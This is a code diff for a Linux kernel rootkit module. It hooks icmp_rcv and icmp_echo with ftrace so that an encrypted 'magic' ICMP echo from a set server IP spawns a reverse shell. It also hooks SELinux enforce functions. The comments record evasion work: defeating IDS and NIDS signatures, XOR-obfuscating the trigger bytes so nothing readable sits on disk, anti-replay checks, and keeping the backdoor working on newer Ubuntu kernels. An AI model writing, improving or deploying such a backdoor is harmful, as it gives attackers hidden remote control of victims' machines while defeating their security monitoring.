@@ -267,95 +267,104 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
     struct icmphdr *icmph;
     u32 trigger_ip;
     struct revshell_work *rw;
-    
-    if (!skb)
-        goto out;
-    pr_warn("nch_icmp_dbg: hook called skb=%px\n", skb);
+
+    if (!skb) goto out;
     iph = ip_hdr(skb);
-    if (!iph || iph->protocol != IPPROTO_ICMP) {
-        pr_warn("nch_icmp_dbg: not ICMP proto=%u\n", iph ? iph->protocol : 0);
-        goto out;
-    }
+    if (!iph || iph->protocol != IPPROTO_ICMP) goto out;
     icmph = icmp_hdr(skb);
-    if (!icmph)
-        goto out;
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL))
-        goto out;
-    pr_warn("nch_icmp_dbg: saddr=%08x tip=%08x type=%u seq=%u tot=%u\n",
-        ntohl(iph->saddr), ntohl(trigger_ip),
-        icmph->type, ntohs(icmph->un.echo.sequence),
-        ntohs(iph->tot_len));
-        
+    if (!icmph) goto out;
+    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) goto out;
+
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
-        /* v8.6 (T2): constant seq was a trivial NIDS rule. Accept a
-         * window: seq in [MAGIC_SEQ, MAGIC_SEQ + TRIGGER_SEQ_WINDOW).
-         * trigger.py sends MAGIC_SEQ + (ts % WINDOW) — varies per packet,
-         * still filterable by the receiver, no shared state needed. */
         ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
         ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
-
-        /* Encrypted trigger (v5): payload = [12B nonce][12B ct].
-         * ct decrypts to: "SINGTRIG" magic (8B) || low 4B of unix ts.
-         * Verify magic + timestamp window ±30s (anti-replay).
-         * No plaintext "SINGTRIG" on the wire — IDS signature-proof. */
         u8 *payload = (u8 *)(icmph + 1);
-        /* v8.8: skb_end_pointer(skb) returns skb->head+skb->end (the
-         * headroom buffer end, not the data end). On 6.8 paged skbs this
-         * underflows or overshoots, making payload_len < 24 → all trigger
-         * packets rejected. Use IP tot_len which is always correct. */
         unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
             - (unsigned int)(iph->ihl * 4)
             - (unsigned int)sizeof(struct icmphdr);
-
         if (payload_len >= 24) {
-            u8 pt[12];
-            u32 ts;
-            u64 now = ktime_get_real_seconds();
-            /* v8.5 (critic T3): magic stored XOR-obfuscated in .rodata;
-             * decode on the stack here — no plaintext bytes on disk. */
-            u8 magic[ICMP_MAGIC_PAYLOAD_LEN];
-            /* v8.6 anti-fold: const array + constant XOR gets folded by
-             * GCC into the PLAINTEXT result in .rodata (verified via
-             * strings on the 5.10 build). volatile storage forces the
-             * decode to stay a runtime operation. */
-            static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] =
-                ICMP_MAGIC_PAYLOAD_ENC;
-            int mi;
-            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++)
-                magic[mi] = magic_enc[mi] ^ 0x5A;
-
+            u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
+            u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
+            static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
+            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc[mi] ^ 0x5A;
             memcpy(pt, payload + 12, 12);
             icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
-
             if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
-                int i;
-                ts = 0;
+                int i; ts = 0;
                 for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
-                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) != 0)
-                        goto out; /* already in flight */
-                    rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                    if (rw) {
-                        INIT_WORK(&rw->work, spawn_revshell);
-                        schedule_work(&rw->work);
-                    } else {
-                        atomic_set(&trigger_inflight, 0);
+                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
+                        rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
+                        if (rw) { INIT_WORK(&rw->work, spawn_revshell); schedule_work(&rw->work); }
+                        else atomic_set(&trigger_inflight, 0);
                     }
                 }
             }
         }
     }
-    
 out:
     return orig_icmp_rcv(skb);
 }
 
+/* v8.8 (C8-6.8 fix): icmp_rcv IPMODIFY hook may silently fail on Ubuntu 6.8
+ * (CONFIG_CALL_DEPTH_TRACKING / RETPOLINE interaction). icmp_echo is called
+ * FROM icmp_rcv for ICMP_ECHO type — hook both to guarantee coverage.
+ * Same trigger logic; atomic_cmpxchg prevents double-spawn. */
+static asmlinkage int (*orig_icmp_echo)(struct sk_buff *);
+notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
+{
+    struct iphdr *iph;
+    struct icmphdr *icmph;
+    u32 trigger_ip;
+    struct revshell_work *rw;
+
+    if (!skb) goto echo_out;
+    iph = ip_hdr(skb);
+    if (!iph) goto echo_out;
+    icmph = icmp_hdr(skb);
+    if (!icmph) goto echo_out;
+    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) goto echo_out;
+
+    /* icmp_echo is called only for ICMP_ECHO — skip type check */
+    if (iph->saddr == trigger_ip &&
+        ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
+        ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
+        u8 *payload = (u8 *)(icmph + 1);
+        unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
+            - (unsigned int)(iph->ihl * 4)
+            - (unsigned int)sizeof(struct icmphdr);
+        if (payload_len >= 24) {
+            u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
+            u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
+            static volatile const u8 magic_enc2[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
+            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc2[mi] ^ 0x5A;
+            memcpy(pt, payload + 12, 12);
+            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
+            if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
+                int i; ts = 0;
+                for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
+                if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
+                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
+                        rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
+                        if (rw) { INIT_WORK(&rw->work, spawn_revshell); schedule_work(&rw->work); }
+                        else atomic_set(&trigger_inflight, 0);
+                    }
+                }
+            }
+        }
+    }
+echo_out:
+    return orig_icmp_echo ? orig_icmp_echo(skb) : 0;
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
-    HOOK("icmp_rcv", hook_icmp_rcv, &orig_icmp_rcv),
-    HOOK("sel_read_enforce", hook_sel_read_enforce, &orig_sel_read_enforce),
-    HOOK("sel_write_enforce", hook_sel_write_enforce, &orig_sel_write_enforce),
+    HOOK("icmp_rcv",           hook_icmp_rcv,          &orig_icmp_rcv),
+    /* v8.8: icmp_echo backup in case icmp_rcv IPMODIFY silently fails on 6.8 */
+    HOOK("icmp_echo",          hook_icmp_echo,         &orig_icmp_echo),
+    HOOK("sel_read_enforce",   hook_sel_read_enforce,  &orig_sel_read_enforce),
+    HOOK("sel_write_enforce",  hook_sel_write_enforce, &orig_sel_write_enforce),
 };
 #else
 /*
@@ -450,7 +459,9 @@ notrace int hiding_icmp_init(void)
         selinux_state_ptr = (void *)addr;
     
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-    return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    /* Use optional so sel_* hooks (SELinux-only) don't fail insmod on
+     * AppArmor distros (Ubuntu 24.04). icmp_rcv + icmp_echo are primary. */
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 #else
     return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 #endif
